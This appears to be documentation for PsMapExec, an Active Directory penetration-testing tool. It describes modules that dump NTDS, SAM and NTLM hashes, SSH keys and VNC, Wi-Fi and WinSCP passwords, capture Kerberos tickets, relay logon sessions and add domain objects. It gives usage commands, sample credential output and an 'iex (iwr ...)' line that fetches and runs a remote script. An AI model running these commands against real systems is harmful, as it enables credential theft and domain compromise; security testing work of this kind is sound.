+```powershell
+# Standard execution
+PsMapExec [Method] -targets "DC02.Security.local" -Module NTDS -ShowOutput
+```
+### Example Output
+```
+PS > PsMapExec wmi -Targets DC02 -Module NTDS -ShowOutput
+
+WMI   10.10.10.111    DC02.security.local   Windows Server 2019 Standard   [+] SUCCESS
+
+DC01$::aad3b435b51404eeaad3b435b51404ee:04b219f63c94d1405ce3d11b64dcafe3:::
+krbtgt::aad3b435b51404eeaad3b435b51404ee:bca1f3ee9cb3b27da08a2d754fffff7d:::
+Administrator::aad3b435b51404eeaad3b435b51404ee:602f5c34346bc946f9ac2c0922cd9ef6:::
+SECURITY-CA$::aad3b435b51404eeaad3b435b51404ee:6e0028f4965e20e922fde677e40f9831:::
+WS-APPLOCKER$::aad3b435b51404eeaad3b435b51404ee:8d827964afd7526ebd1c9fddbd85f899:::
+
+<-- Snip -->
+```
+
+### Parsing
+PsMapExec parses the results from the NTDS dump and presents them in a digestible, structured format. Based on the findings, the parsed data will typically follow a layout similar to the example below:
+
+```
+C:\Users\moe\PME\DCSync\DCSync_Full_Dump
+└── DC02.security.local-NTDS_Parsed_92853
+    ├── Computer Data
+    │   └── Computer-Hashes.txt
+
+    ├── Full NTDS Dump
+    │   └── DC02.security.local-NTDS.txt
+
+    └── User Data
+        ├── 1.All-User-Hashes.txt
+        ├── 1.Enabled-User-Hashes.txt
+        ├── 2.All-Users-With-Empty-Passwords.txt
+        ├── 2.Enabled-Users-With-Empty-Passwords.txt
+        ├── 3.All-Users-With-Password-As-Account-Name.txt
+        ├── 3.Enabled-Users-With-Password-As-Account-Name.txt
+        └── 4.Enabled-Users-With-Identical-Passwords.txt
+```
+
+### Purpose of Parsing
+
+The goal of parsing is twofold:
+
+1. **Password Cracking Prep**  
+   - Hashcat-ready files for cracking.
+   - Split into:
+     - Full NTDS dump.
+     - Separate user and computer hash lists.
+
+2. **Client-Facing Findings**  
+   Suitable for inclusion in reports or assessments:
+
+   - Users with **empty passwords** (enabled and disabled).
+   - Users with **empty passwords** (enabled only).
+   - Users where the **password matches the `sAMAccountName`** (enabled and disabled).
+   - Users where the **password matches the `sAMAccountName`** (enabled only).
+   - Enabled users **sharing identical passwords** (password reuse across accounts).
+
+## NTLM
+
+
+**Note:** Does not currently working against Windows Server 2008 / Windows 7 / Windows Server 2012&#x20;
+
+
+This module builds upon the [SessionExec](https://viperone.gitbook.io/pentest-everything/psmapexec/modules/sessionexec) module. Whereby, execution on a remote host will force each user logon session to authenticate to a locally hosted web sever and obtain the users NTLMv1 or NTLMv2 hash.
+
+This modules code is based on a fork of [Get-NetNTLM](https://github.com/The-Viper-One/Get-NetNTLM).
+
+
+If you wish to relay hashes or capture them with Inveigh or Responder, instead use the [SessionRelay](https://viperone.gitbook.io/pentest-everything/psmapexec/modules/sessionrelay) module.
+
+
+For example, assuming the below output. We can see the remote host currently has the users standarduser and srv2019-admin within existing logon sessions. PsMapExec will attempt to obtain each users NTLMv1 or NTLMv2 hash.
+
+```
+C:\Users\SRV2019-Admin>quser
+ USERNAME              SESSIONNAME        ID  STATE   IDLE TIME  LOGON TIME
+ standarduser                              1  Disc            7  04/08/2024 17:14
+ srv2019-admin         console             2  Active      none   04/08/2024 17:18
+```
+
+Output for  NTLM is stored `$PWD\PME\NTLM\`
+
+### Supported Methods
+
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter    | Value | Description                                 |
+| ------------ | ----- | ------------------------------------------- |
+| -ShowOutput  | N/A   | Displays each targets output to the console |
+| -SuccessOnly | N/A   | Display only successful results             |
+
+### Usage
+
+```powershell
+# SMB execution with password authentication, targeting workstations
+PsMapExec SMB -Module SessionExec -Targets "Workstations" -Username [User] -Password [Pass] -Command "whoami /all"
+
+# WinRM execution with hash authentication, targeting servers
+PsMapExec WinRM -Module SessionExec -Targets "Servers" -Username [User] -Hash [Hash] -Command "whoami /all"
+
+# WMI execution with Kerberos ticket authentication (Username not required)
+PsMapExec WMI -Module SessionExec -Targets "All" -Ticket [doI..] 
+```
+
+### Example Output
+```
+PS > PsMapExec wmi -Targets all -Module ntlm -ShowOutput
+
+WMI   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [*] NO RESULTS
+WMI   10.10.10.111    DC02.security.local           Windows Server 2019 Standard      [*] NO RESULTS
+WMI   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SUCCESS
+​
+[*] Invoking Command as [User:administrator] [Session ID:1]
+​
+Administrator::MSSQL02:46ED092BE14DE3FF00000000000000000000000000000000:151D5DA5BBF70C3D2A6F8A7C2C5473E736B3F0E9DA0F5B9A
+:1122334455667788
+
+WMI   10.10.10.100    DC01.security.local           Windows Server 2022 Standard      [+] SUCCESS
+​
+[*] Invoking Command as [User:administrator] [Session ID:1]
+​
+Administrator::SECURITY:1122334455667788:CCD670E128260F9FE8F610915C24D211:0101000000000000272E21392DCADB0134E80284C92EBB
+D9000000000200060053004D0042000100160053004D0042002D0054004F004F004C004B00490054000400120073006D0062002E006C006F00630061
+006C000300280073006500720076006500720032003000300033002E0073006D0062002E006C006F00630061006C000500120073006D0062002E006C
+006F00630061006C00080030003000000000000000000000000030000013B772B7A0FA1926CDE3212F78A280C82E41321D016AD18D0B811E2169FA20
+450A001000000000000000000000000000000000000900300048005400540050002F0044004300300031002E00730065006300750072006900740079
+002E006C006F00630061006C000000000000000000
+​
+[*] Invoking Command as [User:moe] [Session ID:2]
+​
+Moe::SECURITY:1122334455667788:C0223697E5F206B9CBE817506D6EB194:0101000000000000439C823C2DCADB01EC3597FF5D556FE400000000
+0200060053004D0042000100160053004D0042002D0054004F004F004C004B00490054000400120073006D0062002E006C006F00630061006C000300
+280073006500720076006500720032003000300033002E0073006D0062002E006C006F00630061006C000500120073006D0062002E006C006F006300
+61006C00080030003000000000000000010000000020000013B772B7A0FA1926CDE3212F78A280C82E41321D016AD18D0B811E2169FA20450A001000
+000000000000000000000000000000000900300048005400540050002F0044004300300031002E00730065006300750072006900740079002E006C00
+6F00630061006C000000000000000000
+```
+
+### Parsing
+This module's parsing output provides a high-level summary of which user hashes were captured on which systems, along with an indication of whether each hash is NTLMv1 or NTLMv2.
+
+### Example Outout (Parsing)
+```
+Parsing Results
+
+-[DC01.security.local-NTLM]-
+
+Obtained NTLMv2 hash for Administrator
+Obtained NTLMv2 hash for Moe
+
+-[MSSQL02.security.local-NTLM]-
+
+Obtained NTLMv1 hash for Administrator
+
+[*] Outputting all NTLMv2 results to C:\Users\moe\PME\NTLM\All-NTLMv2.txt
+[*] Outputting all NTLMv1 results to C:\Users\moe\PME\NTLM\All-NTLMv1.txt
+[!] You can check to see if the NTLMv1 password is known against https://shuck.sh/get-shucking.php
+```
+
+&nbsp;
+
+&nbsp;
+
+# SAM
+
+Dumps SAM credentials for each target system using a heavily modified version of Invoke-[NTLMExtract.ps1](https://raw.githubusercontent.com/BC-SECURITY/Empire/main/empire/server/data/module_source/credentials/Invoke-NTLMExtract.ps1).
+
+For each system output is stored in $pwd\PME\PME\SAM\\
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description |
+|--------------|-------|-------------|
+| -NoParse     | N/A   | Will omit parsing output from each system and checks for which SAM hashes are valid on multiple systems |
+| -Rainbow     | N/A   | When provided, collected SAM hashes will be compared against an online database ([ntlm.pw](https://ntlm.pw)) |
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results |
+
+### Usage
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module SAM -ShowOutput
+```
+
+### Example Output
+```
+PS > PsMapExec winrm -Targets all -Module sam -ShowOutput
+
+WinRM   10.10.10.111    DC02.security.local           Windows Server 2019 Standard      [+] SUCCESS
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:::
+
+WinRM   10.10.10.17     MSSQL01.security.local        Windows Server 2022 Standard      [+] SUCCESS
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
+MSSQL_Admin:1000:aad3b435b51404eeaad3b435b51404ee:9bff06fe611486579fb74037890fda96:::
+
+WinRM   10.10.10.12     Security-CA.security.local    Windows Server 2019 Standard      [+] SUCCESS
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
+
+WinRM   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SUCCESS
+Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
+MSSQL_Admin:1000:aad3b435b51404eeaad3b435b51404ee:9bff06fe611486579fb74037890fda96:::
+```
+
+### Parsing
+
+PsMapExec parses the results from each system and presents them in a readable, digestible format. It identifies systems that are reusing SAM hashes and outputs all collected hashes in a hashcat-compatible format.
+
+Each hash is prefixed with the system name it was extracted from, making identification easier without compromising hashcat compatibility.
+
+### Example Output (Parsing)
+```
+------------------------- Hashes which are valid on multiple computers -------------------------
+
+Computers: MSSQL01, MSSQL02
+MSSQL_Admin:aad3b435b51404eeaad3b435b51404ee:9bff06fe611486579fb74037890fda96:::
+
+Computers: MSSQL01, MSSQL02, Security-CA, SRV2012
+Administrator:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
+
+Computers: DC01, DC02
+Administrator:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:::
+
+------------------------------ All collected SAM Hashes ----------------------------------------
+
+[DC01]Administrator:500:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:::
+[DC02]Administrator:500:aad3b435b51404eeaad3b435b51404ee:2b576acbe6bcfda7294d6bd18041b8fe:::
+[MSSQL01]Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
+[MSSQL01]MSSQL_Admin:1000:aad3b435b51404eeaad3b435b51404ee:9bff06fe611486579fb74037890fda96:::
+[MSSQL02]Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
+[MSSQL02]MSSQL_Admin:1000:aad3b435b51404eeaad3b435b51404ee:9bff06fe611486579fb74037890fda96:::
+[Security-CA]Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
+[SRV2012]Administrator:500:aad3b435b51404eeaad3b435b51404ee:58a478135a93ac3bf058a5ea0e8fdb71:::
+
+------------------------------------------------------------------------------------------------
+```
+
+&nbsp;
+
+&nbsp;
+
+## SCCM
+
+Dumps local SCCM secrets for Network Access Account credentials and Task sequence data. Collected information is automatically parsed and organized where it will be stored in `$PWD\PME\SCCM\`.
+
+Uses a stripped down and revised version of [SharpSCCM](https://github.com/Mayyhem/SharpSCCM) for execution.
+
+### Supported Methods
+
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description |
+|--------------|-------|-------------|
+| -NoParse     | N/A   | Will omit parsing output from each system. |
+| -ShowOutput  | N/A   | Displays each target's output to the console. |
+| -SuccessOnly | N/A   | Display only successful results. |
+
+### Usage Examples
+
+```powershell
+# SMB execution with password authentication, targeting workstations
+PsMapExec SMB -Targets "Workstations" -Username [User] -Password [Pass] -Module SCCM
+
+# WinRM execution with hash authentication, targeting servers
+PsMapExec WinRM -Targets "Servers" -Username [User] -Hash [Hash] -Module SCCM
+
+# WMI execution with Kerberos ticket authentication (Username not required)
+PsMapExec WMI -Targets "All" -Ticket [doI..] -Module SCCM
+```
+
+&nbsp;
+
+&nbsp;
+
+## SessionExec
+
+The SessionExec module is based on [Leo4j's SessionExec](https://github.com/Leo4j/SessionExec), it uses a PowerShell port of the code  [Invoke-SessionExec](https://github.com/The-Viper-One/Invoke-SessionExec).
+
+This module will connect to the target system elevate to SYSETM and run a specified `-command` as each user on the system that exhibits a logon session.
+
+For example, assuming the below output. We can see the remote host currently has the users moe and administrator with existing logon sessions. PsMapExec will execute a given command within each user context.
+
+```
+C:\Users\SRV2019-Admin>quser
+ USERNAME              SESSIONNAME        ID  STATE   IDLE TIME  LOGON TIME
+ standarduser                              1  Disc            7  04/08/2024 17:14
+ srv2019-admin         console             2  Active      none   04/08/2024 17:18
+```
+
+Output for  SessionExec is stored `$PWD\PME\SCCM\`.
+
+### Supported Methods
+
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter    | Value   | Description |
+|-------------|---------|-------------|
+| -Command    | Command | The command to run as each user. If not specified, a simple "whoami" will be executed. |
+| -ShowOutput | N/A     | Displays each target's output to the console. |
+| -SuccessOnly | N/A    | Display only successful results. |
+
+### Usage
+
+
+```powershell
+# SMB execution with password authentication, targeting workstations
+PsMapExec SMB -Module SessionExec -Targets "Workstations" -Username [User] -Password [Pass] -Command "whoami /all"
+
+# WinRM execution with hash authentication, targeting servers
+PsMapExec WinRM -Module SessionExec -Targets "Servers" -Username [User] -Hash [Hash] -Command "whoami /all"
+
+# WMI execution with Kerberos ticket authentication (Username not required)
+PsMapExec WMI -Module SessionExec -Targets "All" -Ticket [doI..] 
+```
+
+### Example Output
+```
+PS > PsMapExec winrm -Targets all -Module SessionExec -ShowOutput
+
+WinRM   10.10.10.111    DC02.security.local           Windows Server 2019 Standard      [*] NO RESULTS
+WinRM   10.10.10.17     MSSQL01.security.local        Windows Server 2022 Standard      [*] NO RESULTS
+WinRM   10.10.10.6      MSSQL02.security.local        Windows Server 2019 Standard      [+] SUCCESS
+​
+[*] Invoking Command as [User:administrator] [Session ID:1]
+​
+security\administrator
+
+WinRM   10.10.10.100    DC01.security.local           Windows Server 2022 Standard      [+] SUCCESS
+​
+[*] Invoking Command as [User:administrator] [Session ID:1]
+​
+security\administrator
+​
+[*] Invoking Command as [User:moe] [Session ID:2]
+​
+security\moe
+```
+
+&nbsp;
+
+&nbsp;
+
+## SessionRelay
+
+Creates a cmd.exe process as each user logon session on the remote system and connects back to a non-existent share to the host specified by `-ListenerIP`. This can then be used with tools such as Inveigh or Responder to capture NTLMv2 hashes, or with ntlmrelayx to relay captured hashes.
+
+For example, assuming the below output. We can see the remote host currently has the users standarduser and srv2019-admin within existing logon sessions. PsMapExec can force each one of these users to to connect to a non-existing share on a listener and we can capture their NTLMv1 or NTLMv2 hashes.
+
+```
+C:\Users\Administrator.SECURITY> quser
+ 
+ USERNAME              SESSIONNAME        ID  STATE   IDLE TIME  LOGON TIME
+ moe                                       2  Disc            .  21/05/2025 14:33
+ administrator         console             3  Active      none   21/05/2025 17:50
+```
+
+### Supported Methods
+
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description                        |
+|--------------|-------|------------------------------------|
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results    |
+
+### Usage
+
+Before using the module, ensure a listener (Inveigh, Ntlmrelayx, Responder) is running. The below example covers usage for capturing hashes with Inveigh.
+
+```powershell
+# Load Inveigh into memory
+iex (iwr -UseBasicParsing https://raw.githubusercontent.com/Kevin-Robertson/Inveigh/master/Inveigh.ps1)
+
+# Execute Inveigh (as admin), ensuring to specify the current systems IP address
+Invoke-Inveigh -ConsoleOutput Y -NBNS Y -mDNS Y -HTTPS Y -Proxy Y -IP 10.10.10.11
+
+# Run PsMapExec, ensuring -ListenerIP is set to the same IP address as above.
+PsMapExec wmi -Targets all -Module sessionrelay -ListenerIP 10.10.10.11
+```
+
+### Example Output (PsMapExec)
+```
+PS > PsMapExec wmi -Targets MSSQL02 -Module SessionRelay -ShowOutput  -ListenerIP 10.10.10.11
+
+[*] About to relay user Logon Sessions to the provided IP address [10.10.10.11]. Ensure Responder or Inveigh is running!
+
+WMI   10.10.10.6      MSSQL02.security.local   Windows Server 2019 Standard   [+] SUCCESS
+
+[+] Relaying as moe under Session ID:2
+[+] Relaying as administrator under Session ID:3
+```
+
+### Example Output (Inveigh Capture)
+```
+WARNING: [!] Run Stop-Inveigh to stop
+[*] Press any key to stop console output
+[+] [2025-05-21T17:57:31] TCP(445) SYN packet detected from 10.10.10.6:50418
+[+] [2025-05-21T17:57:31] SMB(445) negotiation request detected from 10.10.10.6:50418
+[+] [2025-05-21T17:57:31] SMB(445) NTLM challenge CA043F45F218F5BF sent to 10.10.10.6:50418
+[+] [2025-05-21T17:57:31] SMB(445) NTLMv2 captured for SECURITY\Moe from 10.10.10.6(MSSQL02):50418:
+
+Moe::SECURITY:CA043F45F218F5BF:ABBD6A600858157ADC91747C338077F0:01010000000000002D3C4F7171CADB0171C3E <-- Snip -->
+
+[+] [2025-05-21T17:57:32] SMB(445) NTLM challenge 089FF062A0ED001D sent to 10.10.10.6:50418
+[+] [2025-05-21T17:57:32] SMB(445) NTLMv2 captured for SECURITY\Administrator from 10.10.10.6(MSSQL02):50418:
+
+Administrator::SECURITY:089FF062A0ED001D:B6CEC6BD38A070CC23C2B3027F6A197A:010100000000000011DF587171C <-- Snip -->
+```
+
+&nbsp;
+
+&nbsp;
+
+## SSH
+
+Connects to the remote system and looks for SSH keys and known hosts within each user folder within `.ssh` Collected information is automatically parsed and organized where it will be stored in `$PWD\PME\SSH\`
+
+#### Supported Methods
+
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+|              |     |                                             |
+| ------------ | --- | ------------------------------------------- |
+| -NoParse     | N/A | Will ommit parsing output from each system. |
+| -ShowOutput  | N/A | Displays each targets output to the console |
+| -SuccessOnly | N/A | Display only successful results             |
+
+### Usage Examples
+
+```powershell
+# SMB execution with password authentication, targeting workstations
+PsMapExec SMB -Targets "Workstations" -Username [User] -Password [Pass] -Module SSH
+
+# WinRM execution with hash authentication, targeting servers
+PsMapExec WinRM -Targets "Servers" -Username [User] -Hash [RC4/AES256/NTLM] -Module SSH
+
+# WMI execution with Kerberos ticket authentication (Username not required)
+PsMapExec WMI -Targets "All" -Ticket [doI..] -Module SSH
+```
+
+### Example Output
+```
+PS > PsMapExec wmi -Targets MSSQL02 -Module ssh -ShowOutput
+
+WMI   10.10.10.6      MSSQL02.security.local   Windows Server 2019 Standard   [+] SUCCESS
+
+[Key: C:\Users\Administrator.SECURITY\.ssh\id_ed25519]
+
+-----BEGIN OPENSSH PRIVATE KEY-----
+b3BlbnNzaC1rZXktdjEAAAAACmFlczI1Ni1jdHIAAAAGYmNyeXB0AAAAGAAAABD/1rHaDc
+7PWp+GGHNM8ZfPAAAAGAAAAAEAAAAzAAAAC3NzaC1lZDI1NTE5AAAAIFqduZMpGAsxlIgw
+N47k9l1D6HsB9ovDRZFgFjLfL613AAAAsJPmNU06sq5L8HndGwu9BOL/YJdzUh7uUOFJQb
+5NJPsgGVwEKZKv+5stupXvQM6tPaRjqWfSFMCBth12sdz8kvDmqn7y3EN45Ct6tpOAIjHD
+Y9xEHUerd2ptK2e3kpvRx5036Np8PiQN/4xIpYLv4Jxqbmp0tAtZV8oQwyb8+WLe9QteMM
+HBea5LQ9Po1dEw0pFLcqHGuMGwhEjER2jjy8TGAS9Q7weD3mEBHr5NdBeX
+-----END OPENSSH PRIVATE KEY-----
+
+[Public Key: C:\Users\Administrator.SECURITY\.ssh\id_ed25519.pub]
+
+ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFqduZMpGAsxlIgwN47k9l1D6HsB9ovDRZFgFjLfL613 security\administrator@MSSQL02
+
+[Known Hosts: C:\Users\Administrator.SECURITY\.ssh\known_hosts]
+
+10.10.10.117
+10.10.10.100
+
+[Known Hosts: C:\Users\Administrator.SECURITY\.ssh\known_hosts.old]
+
+10.10.10.100
+```
+
+&nbsp;
+
+&nbsp;
+
+## TGTDeleg
+
+This module builds upon the SessionExec module. Whereby, execution on a remote host will perform a TGTDeleg operation from Rubeus under each user logon on the remote system.
+
+For example, assuming the below output. We can see the remote host currently has the users moe, administrator and protected with existing logon sessions. PsMapExec will perform Rubeus' TGTDeleg command as each user and obtain a usable TGT.
+
+```
+C:\Users\Administrator.SECURITY> quser
+ USERNAME              SESSIONNAME        ID  STATE   IDLE TIME  LOGON TIME
+ moe                                       2  Disc           31  21/05/2025 14:33
+ administrator                             3  Disc            .  21/05/2025 17:50
+ protected             console             4  Active      none   21/05/2025 18:21
+```
+
+Output for  TGTDeleg is stored `$PWD\PME\TGTDeleg\`.
+
+**Note:** There are some limitations with this module. It is not possible to use TGTDeleg to obtain a useable TGT for a user if they are a member of the "Protected Users" group of if they have the flag "This account is sensitive and cant be delegated" enabled.
+
+### Optional Parameters
+
+| Parameter     | Value | Description                        |
+|--------------|-------|------------------------------------|
+| -NoParse     | N/A   | If specified, PsMapExec will not parse the ticket output. |
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results    |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module TGTDeleg
+```
+
+### Example Output
+```
+PS > PsMapExec winrm -Targets servers -Module tgtdeleg -ShowOutput
+
+WinRM   10.10.10.5      SRV2012.security.local       Windows Server 2012 R2 Standard   [*] NO RESULTS
+WinRM   10.10.10.12     Security-CA.security.local   Windows Server 2019 Standard      [*] NO RESULTS
+WinRM   10.10.10.111    DC02.security.local          Windows Server 2019 Standard      [*] NO RESULTS
+WinRM   10.10.10.17     MSSQL01.security.local       Windows Server 2022 Standard      [+] SUCCESS
+​
+[*] Invoking Command as [User:administrator] [Session ID:1]
+​[-] Local user account, skipping...
+
+WinRM   10.10.10.6      MSSQL02.security.local       Windows Server 2019 Standard      [+] SUCCESS
+​
+[*] Invoking Command as [User:moe] [Session ID:2]
+​
+doIFfDCCBXigAwIBBaEDAgEWooIEgDCCBHxhggR4MIIEdKADAgEFoRAbDlNFQ1VSSVRZLkxPQ0FMoiMwIaADAgECoRowGBsGa3JidGd0Gw5TRUNVUklUWS5M
+T0NBTKOCBDQwggQwoAMCARKhAwIBAqKCBCIEggQeK1WoMnfe6ICKWxPrHsjRAb85G15r4D1V36kHReWjSWWfX1qD7eahPAKN/q5INFHA7DpNxx1CtPLJRUHV
+<-- Snip -->
+
+[*] Invoking Command as [User:administrator] [Session ID:3]
+​
+doIF+DCCBfSgAwIBBaEDAgEWooIE8jCCBO5hggTqMIIE5qADAgEFoRAbDlNFQ1VSSVRZLkxPQ0FMoiMwIaADAgECoRowGBsGa3JidGd0Gw5TRUNVUklUWS5M
+T0NBTKOCBKYwggSioAMCARKhAwIBAqKCBJQEggSQXXpMHEymBODNn5+2qp+LXrhK1bsaHeEh/YGDtzzloaPtzWoRMgiFjc6F22Zw9OYhQlld61dmx/27FAig
+<-- Snip -->
+​
+[*] Invoking Command as [User:protected] [Session ID:4]
+
+```
+**Note**: The above user "protected" is a member of the protected users group and as such, it is not possible to obtain a TGT with TGTDeleg.
+
+### Parsing
+
+PsMapExec will parse the results from each system and present the results in a digestible and readable format. The notes field will highlight in yellow any interesting information about each result.  Additionally, the output will generate easy one liner commands to run to impersonate the user.
+
+The table below shows the possible values for the notes field.
+
+| Value                                      | Description |
+|--------------------------------------------|-------------|
+| AdminCount=1                               | Identifies an account that may hold privileged permissions within the domain |
+| Domain Admin, Enterprise Admin, Server Operator, Account Operator | The account is a member of one of these privileged groups |
+
+&nbsp;
+
+&nbsp;
+
+## VNC
+
+### Description
+
+This module  searches for VNC passwords stored in the registry and configuration files for various VNC implementations, including RealVNC, TightVNC, TigerVNC, and UltraVNC. The module  identifies and decrypts these passwords using the DES algorithm with a fixed key. It covers the following VNC implementations:
+
+* **RealVNC:** Searches the registry for VNC server proxy credentials.
+* **TightVNC:** Searches the registry for server passwords, control passwords, and view-only passwords.
+* **TigerVNC:** Searches the registry for server passwords.
+* **UltraVNC:** Searches for passwords in configuration files located in specified directories.
+
+For each system output is stored in `$pwd\PME\PME\VNC\`
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description                        |
+|--------------|-------|------------------------------------|
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results    |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module VNC -ShowOutput
+```
+
+### Example Output
+```
+PS > PsMapExec winrm -Targets servers -Module vnc -ShowOutput
+
+WinRM   10.10.10.100    DC01.security.local          Windows Server 2022 Standard      [*] NO RESULTS
+WinRM   10.10.10.12     Security-CA.security.local   Windows Server 2019 Standard      [*] NO RESULTS
+WinRM   10.10.10.6      MSSQL02.security.local       Windows Server 2019 Standard      [+] SUCCESS
+
+[TightVNC]
+========================================
+Encrypted Password : 72AC5E4A13275F4B
+Decrypted Password : Pass123
+Encrypted Password : F46AAD6037EE12AB
+Decrypted Password : Pass121
+========================================
+
+
+WinRM   10.10.10.17     MSSQL01.security.local       Windows Server 2022 Standard      [*] NO RESULTS
+WinRM   10.10.10.111    DC02.security.local          Windows Server 2019 Standard      [+] SUCCESS
+
+[UltraVNC]
+========================================
+Encrypted Password : B2CE129D0B6C0C7325
+Decrypted Password : Pass001 
+Encrypted Password : 92D91A9BA025BC22C3
+Decrypted Password : ViewPass
+========================================
+```
+&nbsp;
+
+&nbsp;
+
+## Wi-Fi
+
+Identifies Wi-Fi connection credentials on the target
+
+For each system output is stored in `$pwd\PME\PME\Wi-Fi\`
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description                        |
+|--------------|-------|------------------------------------|
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results    |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module WiFi -ShowOutput
+```
+
+### Example Output
+```
+PS > PsMapExec smb-Targets servers -Module wifi -ShowOutput
+
+SMB   10.10.10.100    DC01.security.local          Windows Server 2022 Standard      [*] NO RESULTS
+SMB   10.10.10.12     Security-CA.security.local   Windows Server 2019 Standard      [*] NO RESULTS
+SMB   10.10.10.6      MSSQL02.security.local       Windows Server 2019 Standard      [+] SUCCESS
+
+PROFILE_NAME      PASSWORD
+-------------      --------
+HomeNetwork        myhomewifi123
+OfficeWiFi         SecurePass!2023
+CafeFreeWiFi       password123
+```
+
+&nbsp;
+
+&nbsp;
+
+## WinSCP
+
+This module iterates through  the registry and identifies WinSCP session information, attempts to decrypt it and shows the plaintext session information.
+
+For each system output is stored in `$pwd\PME\PME\WinSCP\`
+
+### Supported Methods
+
+* MSSQL
+* SMB
+* SessionHunter
+* WMI
+* WinRM
+
+### Optional Parameters
+
+| Parameter     | Value | Description                        |
+|--------------|-------|------------------------------------|
+| -ShowOutput  | N/A   | Displays each target's output to the console |
+| -SuccessOnly | N/A   | Display only successful results    |
+
+### Usage
+
+```powershell
+# Standard execution
+PsMapExec [Method] -targets All -Module WinSCP -ShowOutput
+```
+
+### Example Output
+```
+PS > PsMapExec winrm -Targets servers -Module winscp -ShowOutput
+
+WinRM   10.10.10.12     Security-CA.security.local   Windows Server 2019 Standard      [*] NO RESULTS
+WinRM   10.10.10.17     MSSQL01.security.local       Windows Server 2022 Standard      [*] NO RESULTS
+WinRM   10.10.10.111    DC02.security.local          Windows Server 2019 Standard      [*] NO RESULTS
+WinRM   10.10.10.6      MSSQL02.security.local       Windows Server 2019 Standard      [+] SUCCESS
+
+User              Session                               Hostname         Username             Password                  
+
+----              -------                               --------         --------             --------                  
+MSSQL02\protected AKIAIOSFODNN7EXAMPLE@s3.amazonaws.com s3.amazonaws.com AKIAIOSFODNN7EXAMPLE wJalrXUtnFEMI/K7MDENG/b...
+
+
+User              Session               Hostname     Username Password   
+----              -------               --------     -------- --------   
+MSSQL02\protected scp_user@secure.local secure.local scp_user Passw0rd111
+```
+
+&nbsp;
+
+&nbsp;
+
+
+## LDAP / LDAPS
+
+The following modules below are all exclusive to the LDAP or LDAPS method within PsMapExec.
+
+```powershell
+PsMapExec LDAP -Targets DC01.security.local -Module "<ModuleName>"
+PsMapExec LDAPS -Targets DC01.security.local -Module "<ModuleName>"
+```
+
+## MAQ
+
+Gets the domain Machine Account Quota value.
+
+```powershell
+PsMapExec ldap -Targets DC01 -Username Arbiter -Password "Password123!"  -Module MAQ
+```
+```
+PS > PsMapExec ldap -Targets DC01.Security.local -Module maq
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+Machine Account Quota: 10
+```
+### AddComputer
+
+Adds a new computer account to the domain
+
+```powershell
+PsMapExec ldap -Targets DC01 -Module addcomputer
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module addcomputer
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Added Computer to security.local! 
+
+[*] Name     : Evil_yJbI 
+[*] Pass     : l8aTPjULv4QIdKMW 
+[*] DN       : CN=Evil_yJbI,CN=Computers,DC=security,DC=local
+```
+
+### AddSPN
+
+Adds a new random SPN to the target account
+
+```powershell
+PsMapExec ldap -Targets DC01 -Module AddSPN -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+```
+```
+PS > PsMapExec ldap -Targets DC01 -Module AddSPN -TargetDN "CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL"
+
+LDAP   10.10.10.100    DC01.security.local   Windows Server 2022 Standard   [+] SUCCESS
+
+[*] Successfully set SPN "cifs/J30ZiozDkMQL4qbd.domain.com" for CN=Moe,CN=Users,DC=SECURITY,DC=LOCAL
+```
+### RemoveSPN
+
